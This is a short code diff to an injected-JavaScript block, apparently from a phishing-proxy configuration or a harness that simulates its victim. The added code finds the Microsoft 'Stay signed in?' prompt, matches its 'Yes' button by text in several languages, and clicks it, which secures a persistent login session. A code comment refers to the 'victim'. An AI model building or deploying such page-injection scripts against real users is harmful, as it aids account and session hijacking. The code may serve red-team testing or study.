@@ -587,7 +587,12 @@ inject_js: |
           if (!clickedYes) {
             var text = (document.body && document.body.innerText) || '';
             var isKmsi = /\/kmsi(\/|\?|$)/.test(location.pathname) || /stay signed in\?/i.test(text);
-            var yes = document.querySelector('#idSIButton9') || document.querySelector('input[value="Yes"]');
+            var yes = document.querySelector('#idSIButton9') || document.querySelector('input[value="Yes"]') ||
+              // The MSA KMSI view is a plain <button>Yes</button> (no idS* ids), so
+              // match it by text; a real victim would click it themselves.
+              [...document.querySelectorAll('button,a,[role=button]')].find(function (el) {
+                return /^(yes|ja|sí|si|oui|sim)$/i.test((el.innerText || '').trim());
+              });
             if (isKmsi && yes && !/no/i.test(yes.value || '')) { clickedYes = true; yes.click(); return; }
           }
         } catch (e) {}
